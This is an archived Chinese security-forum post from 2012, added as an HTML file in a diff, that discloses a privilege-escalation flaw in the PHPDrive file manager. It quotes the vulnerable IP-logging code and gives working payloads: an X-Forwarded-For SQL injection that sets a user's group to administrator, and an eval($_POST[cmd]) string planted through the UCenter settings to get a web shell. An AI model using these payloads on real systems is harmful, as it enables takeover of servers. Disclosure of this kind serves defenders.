@@ -1,0 +1,158 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>PHPDrive权限提升漏洞</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>PHPDrive权限提升漏洞</h1>
+
+<div class="meta">
+
+作者：zxsk2222
+
+<br>
+
+发布时间：2012-12-27 17:34:33
+
+<br>
+
+浏览：3488
+
+&nbsp;&nbsp;
+
+评论：3
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">PHPDrive权限提升漏洞</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2012-12-27 17:34:33</span>
+<span class="meta_comments"><a href="articles-21419.html#comments">3</a></span>
+                        <span class="meta_author"><a href="members-profile-1488.html" title="zxsk2222" rel="author" class="article-meta-data"><i class="fa fa-user"></i>zxsk2222</a></span>
+                        <span class="meta_eyes">3488</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">PHPDrive 是一套运行于 PHP 环境的文件管理系统，可以应用于网盘、企业文件管理、学校、团队管理、软件站、文件CMS等<br>
+<br>
+简单分析了一下代码，<br>
+<br>
+<br>
+文件 includes/user.lib.php<br>
+行87<br>
+<br>
+function get_ip() {<br>
+ if(isset($_SERVER["HTTP_X_FORWARDED_FOR"])&amp;&amp;$_SERVER["HTTP_X_FORWARDED_FOR"]) $ip = $_SERVER["HTTP_X_FORWARDED_FOR"];.<br>
+<br>
+在用户注册与登录 处module/disk/account.lead.php<br>
+<br>
+行198<br>
+ //更新本次登录IP和时间<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$db-&gt;Query('UPDATE `'.$db-&gt;TPre.'user` SET `before_last_date` = '.$UserArr['last_date'].',`last_date` = '.$NowUnixTime.',`before_last_ip` = "'.$UserArr['last_ip'].'",`last_ip` = "'.get_ip().'" WHERE `uid` = '.$UserArr['uid'].';');//get_ip()入库注入产生<br>
+<br>
+<br>
+ <br>
+ 由于本套程序user与manager是存在于同一个表下的，只是用group字段来区分两者,group=1为管理员，2则为普通用户。所以可以利用以上注入，将普通用户的group值改为1，即可提升权限<br>
+<br>
+实现方法：使用firefox的一款插件x-forwarded-for Header 1.0,将你的IP地址改为123",`group`="1然后登陆，这时候你就是管理员了哦<br>
+<br>
+后台getshell:<br>
+在UCenter设置处，将UC数据库登录名填写为root');eval($_POST[cmd]);?&gt;/* 可以得到一个shell,位置在 data/uc.data.php</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-1488.html"><span>zxsk2222</span></a><span class="posts">8篇文章</span><span class="posts">90篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
